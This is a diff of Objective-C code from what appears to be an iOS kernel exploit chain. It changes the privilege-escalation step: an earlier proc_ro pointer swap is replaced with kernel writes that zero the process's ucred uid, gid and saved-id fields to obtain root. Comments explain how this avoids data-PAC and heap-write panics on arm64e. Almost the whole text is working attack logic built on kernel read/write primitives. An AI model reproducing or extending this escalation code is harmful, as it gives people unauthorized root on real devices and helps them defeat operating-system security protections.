@@ -1680,82 +1680,59 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
     // v65: no bulk session to end — kread64 path, no KBULK
 
-    // B3: Escalation — write target's proc_ro to our proc+0x18
-    // proc+0x18 is a HEAP address. write64_exact/kmax64 panic on heap (H18).
-    // v77: F2-B bypasses H18 validation — if B1b proved it, use it directly.
+    // B3: Escalation — zero our ucred fields directly.
+    // v92: writing proc+0x18 (proc_ro pointer) panics — data PAC on arm64e.
+    // Instead, zero the INTEGER fields in our ucred (no pointers, no PAC).
+    // Offsets from v77 A3 dump: +0x18=uid/gid, +0x20=ruid/rgid, +0x28=svuid/svgid.
     BOOL escalated = NO;
     int writeStatus = KRWStatusInvalidArgument;
-    BOOL socketActive = krw_is_socket_carrier_active();
-    BOOL heapTarget = p && ((p + 0x18) >> 32) != (scratch >> 32);
     BOOL f2bReady = krw_is_f2b_available();
-    [self append:[NSString stringWithFormat:
-        @"B3 PLAN proc=%#llx heapTarget=%d socketActive=%d f2b=%d heapWriteOK=%d",
-        p, heapTarget ? 1 : 0, socketActive ? 1 : 0,
-        f2bReady ? 1 : 0, heapWriteOK ? 1 : 0]];
-    // v91: sync log B3 PLAN
     [self writeRunLog:[NSString stringWithFormat:
-        @"B3_SYNC PLAN heap=%d socket=%d f2b=%d heapOK=%d",
-        heapTarget ? 1 : 0, socketActive ? 1 : 0,
-        f2bReady ? 1 : 0, heapWriteOK ? 1 : 0]];
-    if ([self chainLooksLikeKernelPointer:targetProcRo] &&
-        [self chainLooksLikeKernelPointer:myProcRo] && p) {
-        // v77: F2-B bypasses H18 target validation — heap writes are safe.
-        // The old guard blocked because write64_exact/kmax64 panic on heap.
-        if (heapTarget && !socketActive && !heapWriteOK) {
-            [self append:[NSString stringWithFormat:
-                @"B3 BLOCKED proc+0x18=%#llx is HEAP, F2-B heap test failed — "
-                @"cannot write safely. Need socket carrier or working F2-B.",
-                p + 0x18]];
-            [self append:[NSString stringWithFormat:
-                @"B3 DIAG myProcRo=%#llx targetProcRo=%#llx scratchBase=%#llx",
-                myProcRo, targetProcRo, scratch]];
-        } else {
-            NSString *route = socketActive ? @"socket" :
-                              heapWriteOK  ? @"F2-B" : @"exact-type9";
-            fprintf(stderr, "INTEGRAL B3: WRITE proc+0x18 (%llx): %llx -> %llx route=%s\n",
-                (unsigned long long)(p + 0x18),
-                (unsigned long long)myProcRo, (unsigned long long)targetProcRo,
-                [route UTF8String]);
-            [self append:[NSString stringWithFormat:
-                @"B3 REDIRECT proc=%#llx +0x18: %#llx -> %#llx route=%@",
-                p, myProcRo, targetProcRo, route]];
-            // v91: sync log the write attempt — this is THE escalation write
-            [self writeRunLog:[NSString stringWithFormat:
-                @"B3_SYNC FIRE addr=%#llx val=%#llx route=%@",
-                p + 0x18, targetProcRo, route]];
-            if (socketActive) {
-                writeStatus = krw_kwritebuf(p + 0x18, &targetProcRo,
-                                            sizeof(targetProcRo));
-            } else if (heapWriteOK) {
-                writeStatus = krw_kwrite64_f2b(p + 0x18, targetProcRo);
-            } else {
-                writeStatus = krw_kwrite64_exact(p + 0x18, targetProcRo);
-            }
-            fprintf(stderr, "INTEGRAL B3: write status=%d\n", writeStatus);
-            // v91: sync log the write result immediately
-            [self writeRunLog:[NSString stringWithFormat:
-                @"B3_SYNC WRITE status=%d", writeStatus]];
-            [self append:[NSString stringWithFormat:
-                @"B3 REDIRECT status=%d error=%@", writeStatus,
-                writeStatus == KRWStatusOK ? @"none" : krw_last_error()]];
+        @"B3_SYNC PLAN ucred=%#llx f2b=%d (v92: zero uid fields, no ptr swap)",
+        myUcred, f2bReady ? 1 : 0]];
+    if ([self chainLooksLikeKernelPointer:myUcred] && f2bReady) {
+        // Verify ucred+0x18 holds uid=501 (not shared with kernel)
+        uint64_t preUidGid = 0;
+        krw_kreadbuf(myUcred + 0x18, &preUidGid, sizeof(preUidGid));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B3_SYNC PRE ucred+0x18=%#llx (expect uid=0x1f5)",
+            preUidGid]];
 
-            uint32_t newUID = (uint32_t)getuid();
-            uint32_t newEUID = (uint32_t)geteuid();
-            uint32_t newGID = (uint32_t)getgid();
-            escalated = (newUID == 0);
-            fprintf(stderr, "INTEGRAL B3: RESULT uid=%u euid=%u gid=%u root=%d\n",
-                newUID, newEUID, newGID, escalated ? 1 : 0);
-            // v91: sync log the uid result — THE moment of truth
-            [self writeRunLog:[NSString stringWithFormat:
-                @"B3_SYNC RESULT uid=%u euid=%u gid=%u ROOT=%d",
-                newUID, newEUID, newGID, escalated ? 1 : 0]];
-            [self append:[NSString stringWithFormat:
-                @"B3 uid=%u euid=%u gid=%u ROOT=%d", newUID, newEUID, newGID,
-                escalated ? 1 : 0]];
-        }
+        // Zero ucred+0x18 (cr_uid, cr_gid)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B3_SYNC FIRE1 addr=%#llx (cr_uid/cr_gid)", myUcred + 0x18]];
+        int s1 = krw_kwrite64_f2b(myUcred + 0x18, 0);
+        [self writeRunLog:[NSString stringWithFormat:@"B3_SYNC W1 status=%d", s1]];
+
+        // Zero ucred+0x20 (cr_ruid, cr_rgid)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B3_SYNC FIRE2 addr=%#llx (cr_ruid/cr_rgid)", myUcred + 0x20]];
+        int s2 = krw_kwrite64_f2b(myUcred + 0x20, 0);
+        [self writeRunLog:[NSString stringWithFormat:@"B3_SYNC W2 status=%d", s2]];
+
+        // Zero ucred+0x28 (cr_svuid, cr_svgid)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B3_SYNC FIRE3 addr=%#llx (cr_svuid/cr_svgid)", myUcred + 0x28]];
+        int s3 = krw_kwrite64_f2b(myUcred + 0x28, 0);
+        [self writeRunLog:[NSString stringWithFormat:@"B3_SYNC W3 status=%d", s3]];
+
+        writeStatus = (s1 == 0 && s2 == 0 && s3 == 0) ? 0 : (s1 ?: s2 ?: s3);
+
+        uint32_t newUID = (uint32_t)getuid();
+        uint32_t newEUID = (uint32_t)geteuid();
+        uint32_t newGID = (uint32_t)getgid();
+        escalated = (newUID == 0);
+        fprintf(stderr, "INTEGRAL B3: RESULT uid=%u euid=%u gid=%u root=%d\n",
+            newUID, newEUID, newGID, escalated ? 1 : 0);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"B3_SYNC RESULT uid=%u euid=%u gid=%u ROOT=%d",
+            newUID, newEUID, newGID, escalated ? 1 : 0]];
+        [self append:[NSString stringWithFormat:
+            @"B3 uid=%u euid=%u gid=%u ROOT=%d (v92: ucred zero)",
+            newUID, newEUID, newGID, escalated ? 1 : 0]];
     } else {
-        fprintf(stderr, "INTEGRAL B3: SKIP no valid target or proc\n");
-        [self append:@"B3 SKIP no valid target or proc"];
+        [self writeRunLog:@"B3_SYNC SKIP no ucred or no f2b"];
+        [self append:@"B3 SKIP no valid ucred or f2b not available"];
     }
 
     // B3b: ucred swap — write target's ucred pointer into our proc_ro+0x30.
